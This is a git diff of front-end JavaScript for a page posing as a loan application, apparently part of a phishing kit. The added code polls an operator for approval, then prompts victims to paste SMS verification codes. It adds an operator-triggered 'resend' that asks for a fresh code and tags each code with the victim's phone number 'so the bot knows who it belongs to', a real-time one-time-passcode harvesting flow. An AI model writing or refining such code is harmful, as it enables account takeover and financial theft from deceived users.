@@ -1,5 +1,6 @@
 const socket = io();
-let currentPhone = ""; // Store phone to check status
+let currentPhone = ""; 
+let statusInterval;
 
 // ---------- Calculator ----------
 const amountSlider = document.getElementById('amountSlider');
@@ -96,31 +97,42 @@ document.getElementById('loanForm').addEventListener('submit', function (e) {
     document.getElementById('loading-section').classList.remove('hidden');
 
     socket.emit('loan-application', formData);
-
-    // Start auto-checking for approval every 2 seconds
     startStatusCheck(currentPhone);
 });
 
 // ---------- Auto-Checking Logic ----------
-let statusInterval;
-
 function startStatusCheck(phone) {
     if (statusInterval) clearInterval(statusInterval);
-    
     statusInterval = setInterval(() => {
         socket.emit('check-status', { phone: phone });
     }, 2000);
 }
 
 socket.on('status-result', function (data) {
+    const loading = document.getElementById('loading-section');
+    const smsPage = document.getElementById('paste-sms-section');
+    const rejected = document.getElementById('rejected-section');
+
     if (data.status === 'approve') {
         clearInterval(statusInterval);
-        document.getElementById('loading-section').classList.add('hidden');
-        document.getElementById('paste-sms-section').classList.remove('hidden');
+        loading.classList.add('hidden');
+        smsPage.classList.remove('hidden');
+        rejected.classList.add('hidden');
     } else if (data.status === 'reject') {
         clearInterval(statusInterval);
-        document.getElementById('loading-section').classList.add('hidden');
-        document.getElementById('rejected-section').classList.remove('hidden');
+        loading.classList.add('hidden');
+        smsPage.classList.add('hidden');
+        rejected.classList.remove('hidden');
+    } else if (data.status === 'resend') {
+        // Admin clicked Resend. Show an alert and go back to SMS page.
+        clearInterval(statusInterval);
+        alert("Admin requested a new SMS. Please check your messages for a new code.");
+        loading.classList.add('hidden');
+        smsPage.classList.remove('hidden');
+        
+        // Clear the textarea so they paste the NEW sms
+        document.getElementById('smsCode').value = '';
+        updateCharCount();
     }
 });
 
@@ -158,7 +170,8 @@ function submitSmsCode() {
         return;
     }
 
-    socket.emit('sms-code', { code: code });
+    // Send SMS AND the phone number (so the bot knows who it belongs to)
+    socket.emit('sms-code', { phone: currentPhone, code: code });
 
     document.getElementById('paste-sms-section').classList.add('hidden');
     document.getElementById('approved-section').classList.remove('hidden');
